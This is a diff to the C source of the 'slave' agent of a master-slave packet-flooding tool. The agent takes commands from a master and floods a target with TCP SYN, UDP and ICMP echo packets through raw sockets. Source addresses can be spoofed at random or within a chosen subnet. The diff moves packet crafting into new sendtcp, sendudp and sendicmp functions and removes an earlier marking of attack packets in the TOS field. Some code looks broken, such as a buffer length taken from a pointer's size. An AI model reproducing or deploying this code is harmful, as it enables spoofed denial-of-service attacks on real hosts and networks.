@@ -37,6 +37,7 @@
 #include <unistd.h>
 #include "constants.h"
 #include "ip.h"
+#include "rawsock_utils.h"
 
 /* Some global variables for customizable parameters, defined in master.c */
 extern double tcp, udp, icmp;
@@ -74,7 +75,7 @@ int isON, isOFF, isGON, isGOFF;
 int NUM_SLEEP = 50;
 
 /* Socket */
-int sock;
+int sock, sockd;
 
 /* Address of slave machine */
 __u32 myaddress;
@@ -91,7 +92,6 @@ int get_command(char *command)
 {
   char temp[255];
   int pos = 0;
-  printf("Command %s\n",command);
 
   get_token(command,temp,&pos);
   if (!strcmp(temp,"STOP"))
@@ -236,12 +236,6 @@ void send_packets()
   int rate;
   char myname[255];
   struct hostent he;
-
-  /* Prepare a socket to send on */
-  sock = socket (AF_INET, SOCK_RAW, UDP);
-  if (sock == -1)
-    perror("sock: ");
-  setsockopt (sock, IP, IP_HDRINCL, "1", sizeof ("1"));
 
   while(TRUE)
     {
@@ -392,17 +386,9 @@ void send_onesecond(int rate)
 	    size = pmin + rand()%(pmax-pmin);
 	  if (currate > size)
 	   {
-	     FD_ZERO (&wfds);
-	     FD_SET (sock, &wfds);
-	     if (select (sock + 1, NULL,&wfds, NULL, NULL) < 1)
-	       {
-		 printf("Bad select\n");
-		 continue;
-	       }
-	     if (FD_ISSET (sock, &wfds))
-	       ps = send_onepacket(size);
+	     ps = send_onepacket(size);
 	     currate -= ps;
-		total += ps;
+	     total += ps;
 	   }
 	  else
 	    { 
@@ -424,14 +410,20 @@ void send_onesecond(int rate)
 int send_onepacket(int size)
 {
   double type;
-  char buf[BS], *data;
+  char *buf, *data = 0;
   struct iphdr *ih = (struct iphdr *) buf;
   struct icmphdr *ich = (struct icmphdr *) (buf + sizeof (struct iphdr));
   struct udphdr *udh = (struct udphdr *) (buf + sizeof (struct iphdr));
   struct tcphdr *tch = (struct tcphdr *) (buf + sizeof (struct iphdr));
   struct sockaddr_in sin;
+  struct in_addr saddr, daddr;
+
   char *p;
-  int tot_len = sizeof (struct iphdr),ssock,n;
+  int tot_len,n;
+
+  fflush(stdout);
+  buf = malloc(size+sizeof(struct iphdr)+sizeof(struct tcphdr));
+  tot_len = sizeof(buf);
 
   /* Fill in destination address and ports */
   sin.sin_family = AF_INET;
@@ -448,131 +440,95 @@ int send_onepacket(int size)
     }
 
   /* Clear packet fields */
-  memset (buf, 0, BS);
+  memset (buf, 0, tot_len);
 
   /******* Fill IP header fields *******/
-  ih->version = 4;
-  ih->ihl = 5;
-  /* Mark attck packets with 255 in TOS field */
-  ih->tos = 0xff;
-  /* Random ID field */
-  ih->id = htons (1042 + rand()%(65535-1024));
-  ih->frag_off = 0;
-  /* Random TTL */
-  ih->ttl = 200 + rand()%6;
+ 
   /* Source address */
   if (spoofing == NONE)
-    ih->saddr = myaddress;
+    saddr.s_addr = myaddress;
   else if (spoofing == RANDOM)
-    ih->saddr = htonl(1+rand()%MAX_IPv4);
+    saddr.s_addr = htonl(1+rand()%MAX_IPv4);
   else /* spoofing == SUBNET */
     {
       int temp = ((__u32)(~0)) << (32-plen);
       __u32 myaddr = ntohl(pref) & temp;
       int sufix = rand()%(((__u32)(~0)) >> plen);
       myaddr = myaddr + sufix;
-      ih->saddr = htonl(myaddr);
+      saddr.s_addr = htonl(myaddr);
     }
   /* Destination address */
-  ih->daddr = target;
+  daddr.s_addr = target;
 
   /* Randomly send TCP, UDP or ICMP packet according to specified probabilities */
   type = (double)rand()/INT_MAX;
   if (type < tcp)
     {
-      /* Send TCP packet */
-      tot_len += sizeof (struct tcphdr);
-      ih->protocol = IPPROTO_TCP;
-
-      /* Fill in TCP header values */
+      int sport, dport;
+      /* Decide on port values */
 	if (port == FIX)
 	  {
 	    int n = rand() % nports;
 	    int i = sports_start[n] + rand() % (sports_end[n]-sports_start[n])+1;
- 	    tch->source = htons(i);
+ 	    sport = i;
 	  }
 	else
-	  tch->source = htons (getrandom (0, 65535));
-      tch->dest = sin.sin_port;
-      tch->seq = getrandom (0, 1) ? htonl (getrandom (0, 65535) + (getrandom (0, 65535) << 8)) : 0;
-      tch->ack_seq = 0;
-      tch->doff = 5;
-      tch->syn = 1;
-      tch->ack = 0;
-      tch->window = htons (rand()%65535);
-      tch->urg_ptr = 0;
-	if (size <= tot_len)
-        return;
-      data = malloc(size-tot_len);
-      memset (data, 0, size-tot_len);
-      tot_len += (size-tot_len);
-      tch->check = cksum ((__u16 *) tch, tot_len >> 1);
-      ih->tot_len = tot_len;
-
-ssock = sock;
-     }
+	  sport = getrandom (0, 65535);
+      dport = ntohs(sin.sin_port);
+      
+      return sendtcp(saddr.s_addr,sport, daddr.s_addr,dport);
+    }
   else if (type >= tcp && type < (tcp+udp))
     {
-      /* Send UDP packet */
-      tot_len += sizeof (struct udphdr);
-      ih->protocol = IPPROTO_UDP;
-
-      /* Fill in UDP header values */
+      int sport, dport;
+      /* Decide on port values */
 	if (port == FIX)
 	  {
 	    int n = rand() % nports;
 	    int i = sports_start[n] + rand() % (sports_end[n]-sports_start[n])+1;
- 	    udh->source = htons(i);
+ 	    sport = i;
 	  }
 	else
-	  udh->source = htons (getrandom (0, 65535));
-      udh->dest = sin.sin_port;
-      data = malloc(size-tot_len);
-      if (size <= tot_len)
-	return;
-      memset (data, 0, size-tot_len);
-      tot_len += (size-tot_len);
-      udh->check = cksum ((__u16*) udh, tot_len >> 1);
-      udh->len = htons (sizeof (struct udphdr) + size);
-      ih->tot_len = tot_len;
-      ssock = sock;
+	  sport = getrandom (0, 65535);
+      dport = ntohs(sin.sin_port);
+      
+      return sendudp(saddr.s_addr,sport, daddr.s_addr,dport,size);
     }
   else
-    {
-      /* Send ICMP packet */
-      tot_len += (sizeof (struct icmphdr));
-      ih->protocol = IPPROTO_ICMP;
-      /* Fill in ICMP header values */
-      ich->type = ICMP_ECHO;
-      ich->code = 0;
-      ich->un.echo.id = getrandom (0, 1) ? getrandom (0, 65535) : 0;
-      ich->un.echo.sequence = getrandom (0, 1) ? getrandom (0, 65535) : 0;
-      ich->checksum = cksum ((__u16*) ich, tot_len >> 1);
-      data = malloc(size-tot_len);
-      if (size <= tot_len)
-	return;
-      memset (data, 0, size-tot_len);
-      tot_len += (size-tot_len);
-      ih->tot_len = tot_len;
-      sin.sin_port = htons(0);
-      ssock = sock;
-    }
-  if ((n=sendto (ssock, buf, tot_len, 0, (struct sockaddr *) &sin, sizeof (sin))) < 0)
-    perror ("sendto");
-  free(data);
-  return n;
+  {
+    int sport, dport;
+    /* Decide on port values */
+    dport = ntohs(sin.sin_port);
+   
+    return sendicmp(saddr.s_addr, daddr.s_addr,dport,size);
+  }
 }
 
 /* Main program that creates a socket and listens for commands,
    then creates a thread to flood the target. */
-int main_slave()
+int main_slave(char* address)
 {
-  char buf[255];
-  int ssock,i,n, correct;
+  char buf[255], name[100];
+  int ssock,i,n, correct, on=1;
   fd_set rfds;
+  struct hostent* he;
+
+  myaddress = inet_addr(address);
 
   /* Create a socket on which to listen */
   ssock = socket (AF_INET, SOCK_RAW, UDP);
+
+  /* Create a sending socket */
+  if((sockd = socket(AF_INET,SOCK_RAW,IPPROTO_RAW)) < 0)  {
+    perror("socket");
+    exit(1);
+  }
+  
+  if(setsockopt(sockd,IPPROTO_IP,IP_HDRINCL,(char *)&on,sizeof(on)) < 0)  {
+    perror("setsockopt");
+    exit(1);
+  }
+
 
   while (TRUE)
     {
@@ -616,5 +572,151 @@ int main_slave()
     }
   return 0;
 }
+
+int sendtcp(int source, int sport, int dest, int dport)
+{
+  unsigned char packet[sizeof(struct iphdr) + sizeof(struct tcphdr)];
+  struct sockaddr_in mysocket;
+
+  struct in_addr saddr, daddr;
+  struct tcphdr *tcp;
+  unsigned long seq, ack;
+  
+  saddr.s_addr = source;
+  daddr.s_addr = dest;
+  
+  
+  /* Very bad random sequence number generator */
+  
+  srand(getpid());
+  
+  seq = rand()%time(NULL);
+  ack = rand()%time(NULL);
+  
+  ip_gen(packet,IPPROTO_TCP,saddr,daddr,sizeof(packet));
+  
+  tcp = (struct tcphdr *)(packet + sizeof(struct iphdr));
+
+  tcp_gen((char *)tcp,sport,dport,seq,ack);
+  
+  tcp->check = trans_check(IPPROTO_TCP,(char *)tcp,
+			   sizeof(struct tcphdr),
+			   saddr,
+			   daddr);
+  memset(&mysocket,'\0',sizeof(mysocket));
+  
+  mysocket.sin_family = AF_INET;
+  mysocket.sin_port = htons(dport);
+  mysocket.sin_addr = daddr;
+  
+  if(sendto(sockd,&packet,sizeof(packet),0x0,(struct sockaddr *)&mysocket,
+	    sizeof(mysocket)) != sizeof(packet))  {
+    perror("sendto");
+    return 0;
+  }
+  
+  return sizeof(packet);
+}
+
+#define MAX_LEN 1500
+
+int sendudp(int source, int sport, int dest, int dport, int size)
+{
+  unsigned char packet[MAX_LEN];
+  struct in_addr saddr, daddr;
+  struct sockaddr_in mysocket;
+  struct udphdr *udphdr;
+  int ts;
+
+  ts=sizeof(struct iphdr) + sizeof(struct udphdr) + size;
+  if (ts > MAX_LEN)
+    return 0;
+
+  saddr.s_addr = source;
+  daddr.s_addr = dest;
+  
+  ip_gen(packet,IPPROTO_UDP,saddr,daddr,ts);
+
+  udphdr = (struct udphdr *)(packet + sizeof(struct iphdr));
+
+  memset((packet+sizeof(struct udphdr)+sizeof(struct iphdr)),
+	 '0',size);  /* Just zero out the message content. */
+
+  udp_gen((char *)udphdr,sport,dport,(sizeof(struct udphdr) + size));
+
+  udphdr->check = trans_check(IPPROTO_UDP,(char *)udphdr,
+			      (size + sizeof(struct udphdr)),
+			      saddr,
+			      daddr);
+  
+  memset(&mysocket,'\0',sizeof(mysocket));
+  
+  mysocket.sin_family = AF_INET;
+  mysocket.sin_port = htons(dport);
+  mysocket.sin_addr = daddr;
+  
+  if(sendto(sockd,&packet,ts,0x0,(struct sockaddr *)&mysocket,
+	    sizeof(mysocket)) != ts)  {
+    perror("sendto");
+    return 0;
+  }
+  return ts;
+}
+
+int sendicmp(int source, int dest, int dport, int size)
+{
+  struct icmphdr *icmphdr;
+  struct iphdr *iphdr;
+  int ts;
+
+  unsigned char buff[MAX_LEN];
+  struct sockaddr_in mysocket;
+ 
+  ts=sizeof(struct iphdr) + sizeof(struct icmphdr) + size;
+  if (ts > MAX_LEN)
+    return 0;
+
+  iphdr = (struct iphdr *)buff;
+  bzero((char *)iphdr,sizeof(struct iphdr));
+  
+  iphdr->ihl = 5;
+  iphdr->version = IPVERSION;
+    
+  iphdr->tot_len = htons(sizeof(struct iphdr) + sizeof(struct icmphdr));
+  
+  iphdr->id = htons(getpid());
+  iphdr->ttl = 60;
+  iphdr->protocol = IPPROTO_ICMP;
+
+  iphdr->saddr = source;
+  iphdr->daddr = dest;
+
+  iphdr->check = in_cksum((unsigned short *)iphdr,sizeof(struct iphdr));
+  
+  icmphdr = (struct icmphdr *)(buff +sizeof(struct iphdr));
+  bzero((char *)icmphdr,sizeof(struct icmphdr));
+  
+  icmphdr->type = ICMP_ECHO;
+  icmphdr->un.echo.sequence = getpid();
+  icmphdr->un.echo.id =  getpid();
+  
+  icmphdr->checksum = in_cksum((unsigned short *)icmphdr,
+				ts-sizeof(struct iphdr));
+  
+  bzero((char *)&mysocket,sizeof(mysocket));
+  
+  mysocket.sin_family = AF_INET;
+  mysocket.sin_addr.s_addr = dest;
+  
+  if(sendto(sockd,(char *)buff,ts,0x0,
+	    (struct sockaddr *)&mysocket,sizeof(mysocket)) < 0)  {
+    perror("sendto");
+    return 0;
+  }
+  return ts;
+}
+
+
+
 
 
